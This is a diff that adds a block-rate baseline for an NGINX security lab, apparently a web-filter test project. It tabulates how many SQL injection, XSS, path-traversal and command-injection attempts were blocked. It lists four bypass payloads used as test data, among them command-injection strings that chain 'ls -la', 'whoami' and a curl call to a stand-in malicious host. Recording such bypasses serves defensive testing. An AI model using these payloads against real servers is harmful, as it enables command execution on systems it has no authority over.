@@ -1,0 +1,34 @@
+==============================================================================
+NGINX Security Lab — Block-Rate Baseline
+Recorded: 2026-05-31
+Source: README "Sample results" (regenerable via `make attack && make analyze`)
+==============================================================================
+
+Per-category measured block rates:
+
+  Attack category      Tested   Blocked   Block rate
+  ---------------------------------------------------
+  SQL injection         10        9         90 %
+  XSS                   10       10        100 %
+  Path traversal         8        8        100 %
+  Command injection      9        6         67 %
+  ---------------------------------------------------
+  TOTAL ATTACKS         37       33         89.2 %
+
+Legitimate-traffic control: 4 / 4 allowed (0 false positives).
+
+Documented failing payloads (used as test data for TC-009, TC-021..023):
+
+  - SQLi:        1' AND '1'='1                              -> 200 OK  (BUG-001)
+  - Cmd inj:     127.0.0.1; ls -la                          -> 200 OK  (BUG-002)
+  - Cmd inj:     127.0.0.1; whoami                          -> 200 OK  (BUG-003)
+  - Cmd inj:     localhost && curl http://malicious.com     -> 200 OK  (BUG-004)
+
+Reproduction:
+  $ make start
+  $ make attack         # writes attack_results.json
+  $ make analyze        # writes security_report.json
+  $ cat attack-scripts/attack_results.json | jq '.[] | select(.blocked == false)'
+
+These numbers are the empirical baseline referenced in
+test-summary-report.md section 4.2.
